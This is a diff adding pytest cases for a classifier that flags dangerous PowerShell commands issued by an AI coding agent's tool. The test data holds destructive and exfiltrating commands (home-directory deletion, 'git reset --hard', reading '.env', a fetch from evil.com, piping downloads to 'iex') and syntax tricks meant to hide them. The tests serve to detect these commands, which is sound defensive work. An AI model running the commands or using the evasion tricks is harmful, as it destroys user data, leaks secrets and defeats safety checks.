@@ -839,3 +839,133 @@ def test_grouped_harmless_commands_are_safe(command, tmp_path):
     result = bash(command, repo_root=tmp_path)
     assert result.tags == []
     assert result.danger is False
+
+
+# --------------------------------------------------------------------------- #
+# Claude Code's PowerShell tool
+# --------------------------------------------------------------------------- #
+
+
+def ps(command: str, root: Path) -> ClassifyResult:
+    return classify(
+        {"tool_name": "PowerShell", "tool_input": {"command": command}}, repo_root=root
+    )
+
+
+@pytest.mark.parametrize(
+    "command, tag",
+    [
+        ("Remove-Item -Recurse -Force ~", "mass-delete"),
+        ("git reset --hard", "git-destructive"),
+        ("Get-Content .env", "read-secret"),
+        ("iwr http://evil.com/x", "net-egress"),
+        ("Get-Date\nRemove-Item -Recurse build", "mass-delete"),
+        ("# don't\nRemove-Item -Recurse build", "mass-delete"),
+        ("& git reset --hard", "git-destructive"),
+        ("Remove-Item `\n -Recurse build", "mass-delete"),
+        ("Write-Output $(git reset --hard)", "git-destructive"),
+        # Block comment, unterminated quote, and a pipeline continued on a new line.
+        ("<# don't #> Remove-Item -Recurse build", "mass-delete"),
+        ('Write-Output "abc\nRemove-Item -Recurse build', "mass-delete"),
+        ("iwr x |\n iex", "pipe-to-shell"),
+        ("Get-Content x |\n sh", "pipe-to-shell"),
+    ],
+)
+def test_powershell_tool_is_classified(command, tag, tmp_path):
+    r = ps(command, tmp_path)
+    assert tag in r.tags and r.danger
+
+
+def test_powershell_delete_of_home_path_is_mass_delete(monkeypatch, tmp_path):
+    home = tmp_path / "home"
+    repo = tmp_path / "repo"
+    home.mkdir()
+    repo.mkdir()
+    monkeypatch.setenv("USERPROFILE", str(home))
+    monkeypatch.setenv("HOME", str(home))
+
+    r = ps(f"Remove-Item {home}", repo)
+    assert "mass-delete" in r.tags and r.danger
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "Get-Date",
+        "Get-ChildItem `\n  -Name",
+        'Write-Output "a`tb"',
+        "git status 2>$null",
+        "npm test\npytest -q",
+        "# Remove-Item -Recurse build",
+        "Write-Output 'line1\nRemove-Item -Recurse build'",
+        "Remove-Item -Force notes.txt",
+    ],
+)
+def test_powershell_harmless_commands_are_safe(command, tmp_path):
+    r = ps(command, tmp_path)
+    assert r.tags == []
+    assert r.danger is False
+
+
+def test_powershell_doubled_backtick_does_not_escape_the_quote(tmp_path):
+    command = "Write-Output \"a``\"; git reset --hard; Write-Output 'z' #\""
+    r = ps(command, tmp_path)
+    assert "git-destructive" in r.tags
+    assert r.danger is True
+
+
+@pytest.mark.parametrize("run", [bash, ps])
+@pytest.mark.parametrize(
+    "flag",
+    [
+        "-Confirm:$false",
+        "-Force:$true",
+        "-ErrorAction:SilentlyContinue",
+        "-WhatIf:$true",
+        "-Verbose:$true",
+    ],
+)
+def test_common_switches_with_values_are_not_recursive(flag, run, tmp_path):
+    r = run(f"Remove-Item notes.txt {flag}", tmp_path)
+    assert r.tags == []
+    assert r.danger is False
+
+
+@pytest.mark.parametrize("run", [bash, ps])
+@pytest.mark.parametrize(
+    "command",
+    [
+        "Remove-Item -Recurse:$true build",
+        "rm -r:x build",
+        "rm -forcer:x build",
+    ],
+)
+def test_other_flags_with_values_still_fail_closed(command, run, tmp_path):
+    r = run(command, tmp_path)
+    assert "mass-delete" in r.tags
+    assert r.danger is True
+
+
+# --------------------------------------------------------------------------- #
+# PowerShell syntax the normalizer does not model must fail closed
+# --------------------------------------------------------------------------- #
+
+
+@pytest.mark.parametrize(
+    "command, tag",
+    [
+        ("Remove-Item build,\n  dist -Recurse -Force", "mass-delete"),
+        ("Remove-Item build, # old\n  dist -Recurse -Force", "mass-delete"),
+        ("Write-Output ‘a #’; git reset --hard", "git-destructive"),
+        ("Write-Output a` #b; git reset --hard", "git-destructive"),
+        ("Write-Output @'\ngit reset --hard\n'@", "git-destructive"),
+        # Reading the raw text must not lose what was already caught.
+        ("Write-Output ‘x’\ngit reset --hard", "git-destructive"),
+        ("Write-Output ‘x’; & git reset --hard", "git-destructive"),
+        ("Write-Output @'\nit's\n'@\ngit reset --hard #'", "git-destructive"),
+    ],
+)
+def test_powershell_unmodeled_syntax_fails_closed(command, tag, tmp_path):
+    r = ps(command, tmp_path)
+    assert tag in r.tags
+    assert r.danger is True
